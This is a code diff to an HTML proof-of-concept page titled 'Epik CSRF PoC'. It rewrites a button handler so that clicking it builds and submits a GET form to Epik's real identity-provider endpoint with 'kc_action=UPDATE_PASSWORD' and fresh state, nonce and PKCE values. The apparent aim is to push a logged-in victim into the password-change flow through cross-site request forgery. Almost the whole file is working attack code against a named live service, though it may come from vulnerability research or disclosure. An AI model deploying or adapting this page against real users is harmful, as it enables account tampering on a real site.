@@ -5,23 +5,28 @@
     <title>Epik CSRF PoC</title>
 </head>
 <body>
-    <h2>Epik Authentication Flow Test</h2>
-    <button onclick="runTest()">Run Test</button>
+    <h2>Epik UPDATE_PASSWORD CSRF Test</h2>
+    <button onclick="run()">Run PoC</button>
 <script>
-    function runTest() {
+    function run() {
         const url =
             "https://id.epik.com/auth/realms/epik/protocol/openid-connect/auth" +
             "?client_id=account-console" +
             "&redirect_uri=https%3A%2F%2Fid.epik.com%2Fauth%2Frealms%2Fepik%2Faccount%2Faccount-security%2Fsigning-in" +
-            "&state=cde85c35-cea8-4569-9a6a-c6389075717e" +
+            "&state=6aab2612-14e6-42c1-bc5f-124befe8cb32" +
             "&response_mode=query" +
             "&response_type=code" +
             "&scope=openid" +
-            "&nonce=200c38e9-e9ec-423b-a9db-48dfdd9391e8" +
+            "&nonce=82b40efe-cce0-469b-bf0a-ddeae88d26b1" +
             "&kc_action=UPDATE_PASSWORD" +
-            "&code_challenge=AqSwarKlPPx4cUYKcqoHi4r6MTRmQ2LjRqo_jiRncVA" +
+            "&code_challenge=9ji9fT-qS1DjIELPV1JbLcRsEo_02gC_sepajf8o6Og" +
             "&code_challenge_method=S256";
-        window.location.href = url;
+        const form = document.createElement("form");
+        form.method = "GET";
+        form.action = url;
+        form.target = "_self";
+        document.body.appendChild(form);
+        form.submit();
     }
 </script>
 </body>
